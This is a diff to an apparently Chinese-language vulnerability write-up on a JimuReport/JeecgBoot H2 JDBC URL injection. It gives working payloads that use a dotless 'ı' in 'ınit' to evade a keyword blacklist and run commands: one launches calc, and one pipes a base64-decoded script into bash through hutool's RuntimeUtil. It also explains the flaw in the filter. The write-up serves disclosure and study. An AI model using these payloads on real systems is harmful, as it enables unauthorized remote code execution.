@@ -38,6 +38,12 @@ Connection: keep-alive
 {"dbType":"H2","dbDriver":"org.h2.Driver","dbUrl":"jdbc:h2:mem:test;TRACE_LEVEL_SYSTEM_OUT=3;ınit=CREATE ALIAS EXEC AS 'void cmd_exec(String cmd) throws java.lang.Exception {Runtime.getRuntime().exec(cmd)\\;}'\\;CALL EXEC ('cmd /c calc')\\;","dbUsername":"","dbPassword":""}
 ```
 
+jre环境下可以利用hutool内置的命令执行静态方法
+
+```
+jdbc:h2:mem:t5;TRACE_LEVEL_SYSTEM_OUT=3;ınit=CREATE ALIAS SH FOR "cn.hutool.core.util.RuntimeUtil.execForStr(java.lang.String[])"\;CALL SH('sh','-c','echo <BASE64> | base64 -d | bash')
+```
+
 ## 代码分析
 
 `org.jeecg.modules.jmreport.dyndb.util.b#o`过滤代码如下，针对h2的关键字为`init=`和`runscript`，该代码的逻辑为先将jdbcurl全部转换为小写，再匹配黑名单，但未注意到特殊的unicode字符，攻击者将`init`替换为`ınit`，根据java大小写转换的规则，在将`ınit`转换为小写时，字符不变，因此黑名单并未匹配到该字符。但H2会将整个URL转换为大写，此时`ınit`还原成了`INIT`，造成RCE
